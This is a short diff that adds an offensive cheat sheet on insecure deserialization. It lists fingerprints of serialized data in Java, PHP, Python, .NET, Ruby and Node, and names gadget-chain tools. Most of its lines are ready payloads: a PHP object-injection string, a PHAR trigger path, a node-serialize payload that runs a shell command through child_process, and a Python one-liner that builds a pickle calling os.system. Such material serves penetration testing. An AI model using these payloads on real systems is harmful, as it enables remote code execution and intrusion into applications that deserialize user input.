@@ -1,0 +1,22 @@
+# Insecure Deserialization — recognise & exploit serialized blobs. Detect the format first, then build a gadget chain with the right tool.
+# --- Format fingerprints (what you'll see in cookies / params / bodies) ---
+# Java (base64):            rO0AB...            (0xAC 0xED 0x00 0x05)
+# Java (hex):               aced0005
+# PHP serialized:           O:4:"User":1:{...}  a:2:{...}  s:5:"admin"
+# Python pickle (base64):   gAN... / gASV...     (starts \x80\x04 or \x80\x03)
+# .NET (base64 XML/binary): AAEAAAD/////  or  <ObjectDataProvider
+# Ruby Marshal:             \x04\x08
+# Node node-serialize:      {"rce":"_$$ND_FUNC$$_function(){...}()"}
+# --- PHP object injection (adjust class/props to the app's gadgets) ---
+O:8:"Example":1:{s:3:"cmd";s:2:"id";}
+# PHAR deserialization trigger (file ops on phar:// path)
+phar://./upload/evil.jpg/test.txt
+# --- Node.js node-serialize RCE (unserialize of user input) ---
+{"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('id',function(e,o){console.log(o)})}()"}
+# --- Python pickle RCE (conceptual — generate with the snippet) ---
+# python3 -c "import pickle,os,base64;print(base64.b64encode(pickle.dumps(type('x',(),{'__reduce__':lambda s:(os.system,('id',))})())).decode())"
+# --- Tooling to build real gadget chains ---
+# Java:   ysoserial  (CommonsCollections, Spring, ROME ...)  + ysoserial-modified
+# .NET:   ysoserial.net  (TypeConfuseDelegate, ObjectDataProvider ...)
+# PHP:    phpggc  (Laravel, Symfony, Monolog, Guzzle chains)
+# Ruby:   universal gadget via Marshal
